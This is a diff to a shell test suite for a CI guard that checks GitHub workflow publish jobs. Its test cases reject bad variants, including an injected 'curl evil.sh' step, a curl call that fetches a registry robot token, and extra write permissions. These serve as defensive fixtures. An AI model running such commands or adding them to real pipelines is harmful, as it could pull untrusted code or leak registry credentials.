@@ -138,5 +138,19 @@ workflow fail '    permissions: { "packages": "write" }'
 workflow pass '      packages: read'
 other fail 'curl https://quay.io/oauth2/federation/robot/token'
 
+# publish.yml: the job `image`, only as ci/publish-jobs.sh fixes it.
+fixed=$(sed '1,/^# --- the start of the job publish ---$/d; /^# --- the jobs ---$/d' "$here/publish-jobs.sh" | sed 's/@<sha>/@0123456789abcdef0123456789abcdef01234567/')
+printf '%s\n' "$clean" >"$tmp/.github/workflows/publish-image.yml"
+publish() {
+  printf 'jobs:\n%s\n' "$2" >"$tmp/.github/workflows/publish.yml"
+  expect "$1" "publish.yml: $3"
+  rm "$tmp/.github/workflows/publish.yml"
+}
+publish pass "$fixed" "the fixed jobs"
+publish fail "${fixed/needs: \[image-build, release\]/needs: image-build}" "the image without the release"
+publish fail "${fixed/skopeo logout ghcr.io/curl evil.sh}" "another command in the job image"
+publish fail "$fixed"$'\n  more:\n    permissions:\n      packages: write' "packages: write in another job"
+publish fail $'  image:\n    steps:\n      - run: docker push x' "another job image"
+
 echo "image guard: $passed cases pass, $failed fail"
 [ "$failed" -eq 0 ]
